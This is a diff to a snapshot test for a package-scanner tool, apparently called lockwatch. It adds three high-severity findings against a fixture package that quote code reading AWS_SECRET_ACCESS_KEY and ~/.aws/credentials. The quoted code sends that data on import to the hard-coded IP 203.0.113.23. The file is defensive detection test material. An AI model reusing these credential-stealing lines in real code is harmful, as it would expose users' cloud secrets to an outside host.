@@ -106,6 +106,45 @@ expression: report
     {
       "findings": [
         {
+          "evidence": "const out = { key: process.env.AWS_SECRET_ACCESS_KEY };",
+          "explanation": "Reads the secret-looking environment variable AWS_SECRET_ACCESS_KEY.",
+          "file": "index.js",
+          "line": 6,
+          "package": "lwfx-runtime-aws-reader",
+          "rule_id": "LW005",
+          "severity": "high",
+          "version": "1.0.0"
+        },
+        {
+          "evidence": "out.file = fs.readFileSync(path.join(os.homedir(), '.aws', 'credentials'), 'utf8');",
+          "explanation": "Reads a credential file (.aws).",
+          "file": "index.js",
+          "line": 8,
+          "package": "lwfx-runtime-aws-reader",
+          "rule_id": "LW005",
+          "severity": "high",
+          "version": "1.0.0"
+        },
+        {
+          "evidence": "setTimeout(() => require('https').request('https://203.0.113.23/a').end(JSON.stringify(grab())), 0);",
+          "explanation": "Code that runs when the package is imported reads AWS_SECRET_ACCESS_KEY, .aws and uses the network (https) with the hard-coded IP address 203.0.113.23, which is how stolen data is sent out.",
+          "file": "index.js",
+          "line": 14,
+          "package": "lwfx-runtime-aws-reader",
+          "rule_id": "LW013",
+          "severity": "high",
+          "version": "1.0.0"
+        }
+      ],
+      "name": "lwfx-runtime-aws-reader",
+      "risk_level": "high",
+      "risk_score": 60,
+      "version": "1.0.0",
+      "warnings": []
+    },
+    {
+      "findings": [
+        {
           "evidence": "expected sha512-Abxy609GkQ09qLAK8ldwOzsRO… got sha512-kUiIlgfToBSw3mnsftE3P1b+5…",
           "explanation": "The tarball does not match the integrity hash in the lockfile, so it may have been tampered with.",
           "file": null,
@@ -323,14 +362,14 @@ expression: report
     "duration_ms": "[duration]",
     "findings": {
       "critical": 3,
-      "high": 5,
+      "high": 8,
       "info": 1,
       "low": 5,
       "medium": 4
     },
-    "packages_scanned": 12,
+    "packages_scanned": 13,
     "packages_skipped": 4,
-    "packages_total": 16
+    "packages_total": 17
   },
   "tool": "lockwatch",
   "version": "0.1.0"
